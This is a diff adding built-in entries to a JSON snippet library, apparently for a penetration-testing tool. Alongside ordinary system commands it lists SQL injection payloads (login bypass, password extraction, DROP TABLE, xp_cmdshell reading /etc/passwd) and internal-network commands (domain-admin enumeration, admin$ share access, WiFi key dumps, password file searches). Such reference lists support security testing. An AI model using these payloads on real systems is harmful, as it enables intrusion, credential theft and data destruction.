+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-81c6398176a6",
+      "category": "系统命令",
+      "title": "查看进程列表（Linux）",
+      "command": "ps aux",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-6d2021413032",
+      "category": "系统命令",
+      "title": "检查磁盘错误（Windows）",
+      "command": "chkdsk",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-09c350c9fff9",
+      "category": "系统命令",
+      "title": "模糊查找包含密码的文件（Linux）",
+      "command": "grep -r password .",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-69aa595a2c6b",
+      "category": "系统命令",
+      "title": "模糊查找包含密码的文件（Windows）",
+      "command": "findstr /s /i password *.txt",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-bd9fb8bf1b83",
+      "category": "系统命令",
+      "title": "测试本机连通性",
+      "command": "ping 127.0.0.1",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-49f30edf282c",
+      "category": "系统命令",
+      "title": "磁盘管理（Windows）",
+      "command": "diskpart",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-7c1be3e09b9f",
+      "category": "系统命令",
+      "title": "移动文件（Linux）",
+      "command": "mv 1.txt /tmp",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-229773746743",
+      "category": "系统命令",
+      "title": "移动文件（Windows）",
+      "command": "move 1.txt d:\\",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-011520335931",
+      "category": "系统命令",
+      "title": "立即关机（Linux）",
+      "command": "shutdown -h now",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-8ee248660be5",
+      "category": "系统命令",
+      "title": "立即关机（Windows）",
+      "command": "shutdown /s /f /t 0",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-ea12e970238a",
+      "category": "系统命令",
+      "title": "系统资源使用情况（Linux）",
+      "command": "top -n 1",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-2901bc26d6f7",
+      "category": "系统命令",
+      "title": "连接文件并打印到标准输出设备上",
+      "command": "cat",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令",
+        "cat"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-80730548bbb5",
+      "category": "系统命令",
+      "title": "追踪路由路径（Linux）",
+      "command": "traceroute www.baidu.com",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-05534ff666b4",
+      "category": "系统命令",
+      "title": "追踪路由路径（Windows）",
+      "command": "tracert www.baidu.com",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-2d7eb5d37b12",
+      "category": "系统命令",
+      "title": "重启系统（Linux）",
+      "command": "reboot",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-7f9dc3a4b0fc",
+      "category": "系统命令",
+      "title": "隐藏文件（Windows）",
+      "command": "attrib +h 1.txt",
+      "note": "",
+      "tags": [
+        "系统",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-494139ebdd57",
+      "category": "Web渗透",
+      "title": "SQL 布尔盲注，获取列名的第一个字符",
+      "command": "' OR 1=1 AND ASCII(SUBSTRING((SELECT column_name FROM information_schema.columns WHERE table_name='users' LIMIT 0,1),1,1)) > 64 --",
+      "note": "",
+      "tags": [
+        "sql",
+        "盲注"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-68b2b11abf91",
+      "category": "Web渗透",
+      "title": "SQL 布尔盲注，获取表名字符的 ASCII 值",
+      "command": "' OR ascii(substring((select table_name from information_schema.tables limit 0,1),1,1))>64 --",
+      "note": "",
+      "tags": [
+        "sql",
+        "盲注"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-7256f41d915b",
+      "category": "Web渗透",
+      "title": "SQL 布尔盲注，获取表名的第一个字符",
+      "command": "' OR 1=1 AND ASCII(SUBSTRING((SELECT table_name FROM information_schema.tables LIMIT 0,1),1,1)) > 64 --",
+      "note": "",
+      "tags": [
+        "sql",
+        "盲注"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-d0a8c5324a8b",
+      "category": "Web渗透",
+      "title": "SQL 时间盲注，测试延迟（如果条件为真则延迟 5 秒）",
+      "command": "'; SELECT IF(1=1, SLEEP(5), 0) --",
+      "note": "",
+      "tags": [
+        "sql",
+        "时间盲注"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-02016ff219d5",
+      "category": "Web渗透",
+      "title": "SQL 注入经典攻击，永远为真",
+      "command": "' OR '1'='1' --",
+      "note": "",
+      "tags": [
+        "sql",
+        "注入"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-acc17c546d32",
+      "category": "Web渗透",
+      "title": "SQL 注入，使用 NULL 填充，查找数据表结构",
+      "command": "' UNION SELECT NULL, NULL, NULL, NULL --",
+      "note": "",
+      "tags": [
+        "sql",
+        "注入"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-6c398c64c0b8",
+      "category": "Web渗透",
+      "title": "SQL 注入，使用恒真条件",
+      "command": "' OR 'a'='a' --",
+      "note": "",
+      "tags": [
+        "sql",
+        "注入"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-8693ed377cd7",
+      "category": "Web渗透",
+      "title": "SQL 注入，使用恒真条件为绕过验证",
+      "command": "' OR 'a'='a' AND 1=1 --",
+      "note": "",
+      "tags": [
+        "sql",
+        "注入"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-e2dbbd6471da",
+      "category": "Web渗透",
+      "title": "SQL 注入，使用恒真条件绕过验证",
+      "command": "' OR 1=1;--",
+      "note": "",
+      "tags": [
+        "sql",
+        "注入"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-5514e923ef30",
+      "category": "Web渗透",
+      "title": "SQL 注入，使用简单的恒真条件绕过验证",
+      "command": "' OR 1=1 --",
+      "note": "",
+      "tags": [
+        "sql",
+        "注入"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-4ecf654e6f3b",
+      "category": "Web渗透",
+      "title": "SQL 注入，列出 users 表中的所有记录",
+      "command": "'; SELECT * FROM users --",
+      "note": "",
+      "tags": [
+        "sql",
+        "注入"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-6128680a96a8",
+      "category": "Web渗透",
+      "title": "SQL 注入，列出数据库中的所有表",
+      "command": "'; SELECT * FROM information_schema.tables --",
+      "note": "",
+      "tags": [
+        "sql",
+        "注入"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-91d86229e41f",
+      "category": "Web渗透",
+      "title": "SQL 注入，列出系统目录详情",
+      "command": "'; EXEC xp_cmdshell('ls -la') --",
+      "note": "",
+      "tags": [
+        "sql",
+        "命令执行"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-f6b66fa1e949",
+      "category": "Web渗透",
+      "title": "SQL 注入，删除用户表",
+      "command": "'; DROP TABLE users --",
+      "note": "",
+      "tags": [
+        "sql",
+        "删除"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-05494ac2fade",
+      "category": "Web渗透",
+      "title": "SQL 注入，删除用户表",
+      "command": "' OR 1=1; DROP TABLE users --",
+      "note": "",
+      "tags": [
+        "sql",
+        "删除"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-c9a11ffb9755",
+      "category": "Web渗透",
+      "title": "SQL 注入，字符盲注，获取表名的第一个字符",
+      "command": "' AND ASCII(SUBSTRING((SELECT table_name FROM information_schema.tables LIMIT 0,1),1,1)) > 64 --",
+      "note": "",
+      "tags": [
+        "sql",
+        "盲注"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-966c991fe546",
+      "category": "Web渗透",
+      "title": "SQL 注入，尝试利用 UNION 查询泄露数据",
+      "command": "' UNION SELECT NULL, null, null --",
+      "note": "",
+      "tags": [
+        "sql",
+        "注入"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-8f9359f28be8",
+      "category": "Web渗透",
+      "title": "SQL 注入，执行操作系统命令，列出目录",
+      "command": "'; EXEC xp_cmdshell('dir') --",
+      "note": "",
+      "tags": [
+        "sql",
+        "命令执行"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-7b40e17e6a60",
+      "category": "Web渗透",
+      "title": "SQL 注入，时间盲注，通过延迟测试数据库连接",
+      "command": "'; SELECT SLEEP(5) --",
+      "note": "",
+      "tags": [
+        "sql",
+        "时间盲注"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-7cc78eea628a",
+      "category": "Web渗透",
+      "title": "SQL 注入，条件控制为真",
+      "command": "' AND 1=1 --",
+      "note": "",
+      "tags": [
+        "sql",
+        "注入"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-d96dcb695acb",
+      "category": "Web渗透",
+      "title": "SQL 注入，查询 admin 用户的密码",
+      "command": "'; SELECT password FROM users WHERE username='admin' --",
+      "note": "",
+      "tags": [
+        "sql",
+        "注入"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-2978414fd385",
+      "category": "Web渗透",
+      "title": "SQL 注入，查询所有用户",
+      "command": "'; SELECT * FROM users --",
+      "note": "",
+      "tags": [
+        "sql",
+        "注入"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-ebc20eed8a9d",
+      "category": "Web渗透",
+      "title": "SQL 注入，检查特定用户的凭证",
+      "command": "' OR EXISTS(SELECT * FROM users WHERE username='admin' AND password='password') --",
+      "note": "",
+      "tags": [
+        "sql",
+        "注入"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-8ad5a59b7de3",
+      "category": "Web渗透",
+      "title": "SQL 注入，检测是否存在 admin 用户",
+      "command": "' OR EXISTS(SELECT * FROM users WHERE username='admin') --",
+      "note": "",
+      "tags": [
+        "sql",
+        "注入"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-d6ac65d9def3",
+      "category": "Web渗透",
+      "title": "SQL 注入，测试条件为真",
+      "command": "' AND 1=1 --",
+      "note": "",
+      "tags": [
+        "sql",
+        "注入"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-bb6afe72e1cf",
+      "category": "Web渗透",
+      "title": "SQL 注入，经典的真值条件攻击",
+      "command": "' OR 1=1; --",
+      "note": "",
+      "tags": [
+        "sql",
+        "注入"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-ef31e9a8efcd",
+      "category": "Web渗透",
+      "title": "SQL 注入，联合查询用户的用户名和密码",
+      "command": "' UNION SELECT username, password FROM users --",
+      "note": "",
+      "tags": [
+        "sql",
+        "注入"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-5eddd8ea7eab",
+      "category": "Web渗透",
+      "title": "SQL 注入，联合查询返回 NULL",
+      "command": "' UNION SELECT null, null, null --",
+      "note": "",
+      "tags": [
+        "sql",
+        "注入"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-2dcb8bd5577f",
+      "category": "Web渗透",
+      "title": "SQL 注入，获取列名的第一个字符",
+      "command": "' AND ASCII(SUBSTRING((SELECT column_name FROM information_schema.columns WHERE table_name='users' LIMIT 0,1),1,1)) > 64 --",
+      "note": "",
+      "tags": [
+        "sql",
+        "盲注"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-6381d25e72fd",
+      "category": "Web渗透",
+      "title": "SQL 注入，获取当前系统用户",
+      "command": "'; EXEC xp_cmdshell('whoami') --",
+      "note": "",
+      "tags": [
+        "sql",
+        "命令执行"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-c8dc73e5cf31",
+      "category": "Web渗透",
+      "title": "SQL 注入，读取 Linux 系统文件",
+      "command": "'; EXEC xp_cmdshell('cat /etc/passwd') --",
+      "note": "",
+      "tags": [
+        "sql",
+        "文件读取"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-570fe28d78b2",
+      "category": "Web渗透",
+      "title": "SQL 注入，进行时间盲注，延迟响应",
+      "command": "' OR sleep(10) --",
+      "note": "",
+      "tags": [
+        "sql",
+        "时间盲注"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-998052ffc504",
+      "category": "Web渗透",
+      "title": "SQL 注入，通过 XML 执行当前数据库用户",
+      "command": "' OR UPDATEXML(1,concat(0x3a, user()),null) --",
+      "note": "",
+      "tags": [
+        "sql",
+        "注入"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-711ab679e205",
+      "category": "Web渗透",
+      "title": "SQL 注入，逻辑判断为假",
+      "command": "' AND 1=2 --",
+      "note": "",
+      "tags": [
+        "sql",
+        "注入"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-b44d4a803ad7",
+      "category": "Web渗透",
+      "title": "SQL 联合注入，获取当前用户和数据库信息",
+      "command": "' UNION SELECT 1, user(), database() --",
+      "note": "",
+      "tags": [
+        "sql",
+        "注入"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-a8bbbcf6b44e",
+      "category": "内网渗透",
+      "title": "使用 PostgreSQL 命令行连接数据库",
+      "command": "psql -U postgres -h target.com -d targetdb -W",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-e59121f0bb63",
+      "category": "内网渗透",
+      "title": "使用 PowerShell 获取操作系统信息",
+      "command": "powershell Get-WmiObject Win32_OperatingSystem",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-f6fbea432b13",
+      "category": "内网渗透",
+      "title": "列出域管理员组成员",
+      "command": "net group \"Domain Admins\" /domain",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-44afb2516d6c",
+      "category": "内网渗透",
+      "title": "列出所有域用户",
+      "command": "net user /domain",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-794aa789596b",
+      "category": "内网渗透",
+      "title": "列出计划任务",
+      "command": "schtasks /query /fo LIST /v",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-4532841e7685",
+      "category": "内网渗透",
+      "title": "尝试访问 admin$ 共享",
+      "command": "net use \\\\target\\admin$",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-f34d63b40762",
+      "category": "内网渗透",
+      "title": "尝试连接目标主机的 C 盘共享",
+      "command": "net use \\\\target\\c$",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-674f4718ccf9",
+      "category": "内网渗透",
+      "title": "尝试连接远程 ADMIN$ 共享",
+      "command": "net use \\\\192.168.1.1\\c$",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-70fd158787a8",
+      "category": "内网渗透",
+      "title": "显示当前用户名",
+      "command": "echo %username%",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-757f99839d31",
+      "category": "内网渗透",
+      "title": "显示计算机名",
+      "command": "echo %computername%",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-0720d955676b",
+      "category": "内网渗透",
+      "title": "查找包含密码的文本文件",
+      "command": "findstr /si password *.txt",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-81c1e4824fdc",
+      "category": "内网渗透",
+      "title": "查找文件路径中包含 password 的文件",
+      "command": "dir /s /b password.txt",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-069211f254d4",
+      "category": "内网渗透",
+      "title": "查看 ARP 缓存表",
+      "command": "arp -a",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-499e2ffd9a62",
+      "category": "内网渗透",
+      "title": "查看 LSASS 进程状态",
+      "command": "tasklist /fi \"imagename eq lsass.exe\"",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-c18585dc66fc",
+      "category": "内网渗透",
+      "title": "查看 SMB 端口状态",
+      "command": "netstat -ano | findstr :445",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-b1ee506a0410",
+      "category": "内网渗透",
+      "title": "查看 WiFi 密码",
+      "command": "netsh wlan show profile key=clear",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-9ae30dc16b68",
+      "category": "内网渗透",
+      "title": "查看 hosts 文件",
+      "command": "type C:\\Windows\\System32\\drivers\\etc\\hosts",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-8a958cdd6c56",
+      "category": "内网渗透",
+      "title": "查看主机名",
+      "command": "hostname",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-073ce608aec1",
+      "category": "内网渗透",
+      "title": "查看主机详细信息",
+      "command": "systeminfo",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-7f7a16292671",
+      "category": "内网渗透",
+      "title": "查看域中所有计算机",
+      "command": "net view /domain",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
